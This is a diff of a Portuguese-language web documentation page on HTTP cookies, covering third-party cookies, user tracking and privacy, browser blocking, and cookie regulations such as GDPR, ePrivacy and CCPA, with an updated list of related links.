+Mais acima, vimos como o atributo `SameSite` pode ser usado para controlar quando os cookies de terceiros são enviados e que isso pode ajudar a preservar a privacidade do usuário. A privacidade é uma consideração muito importante ao construir sites que, quando bem feita, pode gerar confiança nos usuários. Se for mal feita, pode destruir completamente essa confiança e causar todo tipo de problema.
+
+Cookies de terceiros podem ser definidos por conteúdo de terceiros incorporado em sites por meio de {{htmlelement("iframe")}}s. Eles têm muitos usos legítimos, como compartilhar informações de perfil do usuário, contar impressões de anúncios ou coletar dados de análise em diferentes domínios relacionados.
+
+No entanto, os cookies de terceiros também podem ser usados para criar experiências invasivas e incômodas para o usuário. Um servidor de terceiros pode criar um perfil do histórico e dos hábitos de navegação de um usuário com base nos cookies enviados a ele pelo mesmo navegador ao acessar vários sites. O exemplo clássico é quando você pesquisa informações sobre um produto em um site e depois é perseguido pela web por anúncios de produtos semelhantes, onde quer que vá.
+
+Alguns navegadores bloqueiam cookies de terceiros por padrão. Cookies de terceiros (ou apenas cookies de rastreamento) também podem ser bloqueados por outras configurações ou extensões do navegador.
+
+> [!NOTE]
+> O bloqueio de cookies pode fazer com que alguns componentes de terceiros (como widgets de redes sociais) não funcionem como o esperado. À medida que os navegadores impõem mais restrições aos cookies de terceiros, os desenvolvedores devem começar a buscar formas de reduzir a dependência deles.
+
+Veja nosso artigo [Cookies de terceiros](/pt-BR/docs/Web/Privacy/Guides/Third-party_cookies) para informações detalhadas sobre cookies de terceiros, os problemas associados a eles e as alternativas disponíveis. Veja nossa página inicial de [Privacidade](/pt-BR/docs/Web/Privacy) para mais informações sobre privacidade em geral.
+
+## Regulamentações relacionadas a cookies
+
+A legislação ou as regulamentações que abrangem o uso de cookies incluem:
+
+- O [Regulamento Geral sobre a Proteção de Dados](https://gdpr.eu/) (GDPR) na União Europeia
+- A Diretiva ePrivacy da UE
+- A Lei de Privacidade do Consumidor da Califórnia (CCPA)
+
+Essas regulamentações têm alcance global. Elas se aplicam a qualquer site da _World Wide_ Web que usuários dessas jurisdições acessem (a UE e a Califórnia, com a ressalva de que a lei da Califórnia se aplica apenas a entidades com receita bruta acima de 25 milhões de dólares, entre outras condições).
+
+Essas regulamentações incluem requisitos como:
+
+- Notificar os usuários de que o seu site usa cookies.
+- Permitir que os usuários recusem o recebimento de alguns ou de todos os cookies.
+- Permitir que os usuários utilizem a maior parte do seu serviço sem receber cookies.
+
+Pode haver outras regulamentações que regem o uso de cookies na sua localidade. Cabe a você conhecê-las e cumpri-las. Existem empresas que oferecem código de "banner de cookies" para ajudar a cumprir essas regulamentações.
+
+> [!NOTE]
+> As empresas devem divulgar os tipos de cookies que usam em seus sites, por transparência e para cumprir as regulamentações. Por exemplo, veja o [aviso do Google sobre os tipos de cookies que ele usa](https://policies.google.com/technologies/cookies#types-of-cookies) e o [Aviso de Privacidade de Sites, Comunicações e Cookies](https://www.mozilla.org/en-US/privacy/websites/#cookies) da Mozilla.
 
 ## Veja também
 
-- {{HTTPHeader("Set-Cookie")}}
-- {{HTTPHeader("Cookie")}}
-- {{domxref("Document.cookie")}}
-- {{domxref("Navigator.cookieEnabled")}}
-- [Inspecionando cookies usando o Inspetor de Armazenamento](https://firefox-source-docs.mozilla.org/devtools-user/storage_inspector/index.html)
-- [Especificação dos cookies: RFC 6265](https://tools.ietf.org/html/rfc6265)
-- [Artigo de Nicholas Zakas sobre cookies](https://www.nczonline.net/blog/2009/05/05/http-cookies-explained/)
-- [Artigo de Nicholas Zakas sobre cookies e segurança](https://www.nczonline.net/blog/2009/05/12/cookies-and-security/)
-- [Cookies HTTP na Wikipedia](https://en.wikipedia.org/wiki/HTTP_cookie)
+- Cabeçalhos HTTP relacionados: {{HTTPHeader("Set-Cookie")}}, {{HTTPHeader("Cookie")}}
+- APIs JavaScript relacionadas: {{domxref("Document.cookie")}}, {{domxref("Navigator.cookieEnabled")}}, [API Cookie Store](/pt-BR/docs/Web/API/Cookie_Store_API)
+- [Cookies de terceiros](/pt-BR/docs/Web/Privacy/Guides/Third-party_cookies)
+- [Especificação dos cookies: RFC 6265](https://datatracker.ietf.org/doc/html/rfc6265)
+- [Cookies, o GDPR e a Diretiva ePrivacy](https://gdpr.eu/cookies/)
